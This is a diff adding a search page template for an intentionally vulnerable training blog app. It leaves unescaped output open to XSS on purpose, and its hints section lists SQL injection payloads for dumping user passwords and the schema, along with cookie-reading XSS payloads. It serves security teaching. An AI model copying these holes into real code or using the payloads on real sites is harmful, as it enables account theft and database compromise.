@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Search - Vulnerable Blog</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <header class="header">
+            <h1>Search Posts</h1>
+            <div class="user-info">
+                <a href="/dashboard" class="btn btn-small">Back to Dashboard</a>
+            </div>
+        </header>
+
+        <main class="main-content">
+            <form action="/search" method="GET" style="margin-bottom: 30px;">
+                <div class="form-group">
+                    <label for="keyword">Search:</label>
+                    <input type="text" id="keyword" name="keyword" value="<%- keyword %>" placeholder="Enter keyword..." style="width: 100%; padding: 10px; border: 1px solid #ddd; border-radius: 4px;">
+                </div>
+                <button type="submit" class="btn">Search</button>
+            </form>
+
+            <% if (keyword) { %>
+                <h2>Results for "<%- keyword %>"</h2>
+                <% if (results && results.length > 0) { %>
+                    <div class="posts-list">
+                        <% results.forEach(function(post) { %>
+                            <div class="post-card">
+                                <h3><a href="/posts/view/<%= post.id %>"><%= post.title %></a></h3>
+                                <div class="post-meta">
+                                    By <a href="/profile/<%= post.username %>"><%= post.username %></a> 
+                                    on <%= new Date(post.created_at).toLocaleDateString('ro-RO') %>
+                                </div>
+                                <div class="post-content">
+                                    <%- post.content.substring(0, 200) %>
+                                    <% if (post.content.length > 200) { %>...
+                                        <a href="/posts/view/<%= post.id %>">Read more</a>
+                                    <% } %>
+                                </div>
+                            </div>
+                        <% }); %>
+                    </div>
+                <% } else { %>
+                    <p class="no-posts">No posts found matching your search.</p>
+                <% } %>
+            <% } %>
+        </main>
+    </div>
+    
+    <% 
+    const pageName = 'Search';
+    const hints = `
+        <div class="hint-section">
+            <h4>sql injection in search</h4>
+            <p>search queries are vulnerable to sql injection.</p>
+            <p><strong>exploit - extract all posts:</strong></p>
+            <pre>' OR '1'='1</pre>
+            <p><strong>exploit - union-based injection:</strong></p>
+            <pre>' UNION SELECT id, username, password, email, null FROM users --</pre>
+            <p>the vulnerable query:</p>
+            <pre>SELECT * FROM posts WHERE title LIKE '%" + keyword + "%'</pre>
+        </div>
+        
+        <div class="hint-section">
+            <h4>reflected xss in search</h4>
+            <p>search keywords are reflected in the page without encoding.</p>
+            <p><strong>exploit - basic alert:</strong></p>
+            <pre>&lt;svg onload="alert(1)"&gt;
+&lt;img src=x onerror="alert(1)"&gt;</pre>
+            <p><strong>exploit - steal cookies:</strong></p>
+            <pre>&lt;img src=x onerror="alert(document.cookie)"&gt;</pre>
+            <p>the javascript executes when search results are displayed. attacker can steal session tokens and perform actions on behalf of the user.</p>
+        </div>
+        
+        <div class="hint-section">
+            <h4>information disclosure</h4>
+            <p>error messages reveal database structure and table names.</p>
+            <p><strong>exploit:</strong> search for <code>' OR 1=1 UNION SELECT sql FROM sqlite_master --</code> to discover schema.</p>
+        </div>
+        
+        <div class="hint-warning">
+            <strong>warning:</strong> sql injection can lead to complete database compromise.
+        </div>
+    `;
+    %>
+    <%- include('partials/hint-button', { pageName, hints }) %>
+</body>
+</html>
